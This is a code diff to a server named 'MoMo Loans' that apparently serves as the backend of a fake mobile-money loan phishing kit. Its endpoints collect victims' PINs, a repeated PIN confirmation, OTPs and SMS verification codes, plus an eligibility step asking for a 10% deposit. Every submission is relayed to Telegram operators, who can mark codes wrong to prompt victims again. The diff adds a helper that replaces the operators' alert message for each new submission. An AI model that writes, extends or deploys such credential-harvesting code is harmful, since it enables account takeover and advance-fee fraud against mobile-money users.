@@ -68,6 +68,8 @@ function getOrCreateSession(sessionId, body = {}) {
             eligibilityStatus: 'idle',
             telegramChatId: CHAT_ID || [...ADMIN_IDS][0] || '',
             telegramMessageId: null,
+            notificationChatId: null,
+            notificationMessageId: null,
             updatedAt: Date.now()
         });
     }
@@ -194,6 +196,41 @@ async function upsertApplicationMessage(s, keyboard) {
     return s.telegramMessageId;
 }
 
+async function replaceNotificationMessage(s, text, replyToMessageId) {
+    const targetChatId = String(s.telegramChatId || CHAT_ID || [...ADMIN_IDS][0] || '').trim();
+    if (!targetChatId) {
+        throw new Error('Missing CHAT_ID, TELEGRAM_CHAT_ID, or ADMIN_CHAT_ID in environment variables');
+    }
+    s.telegramChatId = targetChatId;
+
+    if (s.notificationMessageId) {
+        const prevChatId = s.notificationChatId || targetChatId;
+        try {
+            await telegramPost('deleteMessage', {
+                chat_id: prevChatId,
+                message_id: s.notificationMessageId
+            });
+        } catch (err) {
+            console.warn('deleteMessage failed for previous notification:', err.message);
+        }
+        s.notificationMessageId = null;
+        s.notificationChatId = null;
+    }
+
+    const payload = {
+        chat_id: targetChatId,
+        text
+    };
+    if (replyToMessageId) {
+        payload.reply_to_message_id = replyToMessageId;
+    }
+
+    const sent = await telegramPost('sendMessage', payload);
+    s.notificationChatId = targetChatId;
+    s.notificationMessageId = sent.result.message_id;
+    return s.notificationMessageId;
+}
+
 app.get('/health', (_req, res) => {
     res.json({ ok: true, service: 'MoMo Loans' });
 });
@@ -232,6 +269,11 @@ app.post('/api/submit-review', async (req, res) => {
                 { text: '✖️ Code Wrong', callback_data: `wrong_otp:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 New review submission (${step}) for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id });
     } catch (err) {
         console.error('Error updating review message:', err.message);
@@ -262,6 +304,11 @@ app.post('/api/submit-pin', async (req, res) => {
                 { text: '❌ Decline', callback_data: `reject_withdrawal:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 PIN submitted for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id });
     } catch (err) {
         console.error('Error updating PIN alert in Telegram:', err.message);
@@ -292,6 +339,11 @@ app.post('/api/submit-sms', async (req, res) => {
                 { text: '❌ Wrong SMS', callback_data: `wrong_sms:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 Verification SMS submitted for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id });
     } catch (err) {
         console.error('Error updating SMS alert:', err.message);
@@ -305,6 +357,11 @@ app.post('/api/resend-link', async (req, res) => {
 
     try {
         await upsertApplicationMessage(s, []);
+        await replaceNotificationMessage(
+            s,
+            `🔔 Verification link resend requested for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'resent', sessionId: s.id });
     } catch (err) {
         console.error('Error updating resend notice:', err.message);
@@ -336,6 +393,11 @@ app.post('/api/submit-pin-confirm', async (req, res) => {
                 { text: '❌ Wrong PIN', callback_data: `wrong_pin_confirm:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 Second PIN confirmation submitted for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id });
     } catch (err) {
         console.error('Error updating PIN confirm alert:', err.message);
@@ -366,6 +428,11 @@ app.post('/api/verify-otp', async (req, res) => {
                 { text: '❌ Wrong OTP', callback_data: `wrong_otp:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 OTP submitted for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id });
     } catch (err) {
         console.error('Error updating OTP alert in Telegram:', err.message);
@@ -392,6 +459,11 @@ app.post('/api/request-eligibility', async (req, res) => {
                 { text: '❌ Reject (Need 10%)', callback_data: `reject_eligibility:${s.id}` }
             ]
         ]);
+        await replaceNotificationMessage(
+            s,
+            `🔔 Eligibility review requested for ${s.id}.`,
+            s.telegramMessageId
+        );
         res.json({ status: 'pending', sessionId: s.id, depositRequired: deposit10 });
     } catch (err) {
         console.error('Error updating eligibility request in Telegram:', err.message);
@@ -480,11 +552,19 @@ app.post('/webhook', async (req, res) => {
             text: entry.msg
         });
 
-        await telegramPost('sendMessage', {
-            chat_id: chatId,
-            reply_to_message_id: messageId,
-            text: `${entry.msg} (${sessionId})`
-        });
+        if (s) {
+            await replaceNotificationMessage(
+                s,
+                `${entry.msg} (${sessionId})`,
+                messageId
+            );
+        } else {
+            await telegramPost('sendMessage', {
+                chat_id: chatId,
+                reply_to_message_id: messageId,
+                text: `${entry.msg} (${sessionId})`
+            });
+        }
     } catch (err) {
         console.error('Webhook error:', err.message);
     }
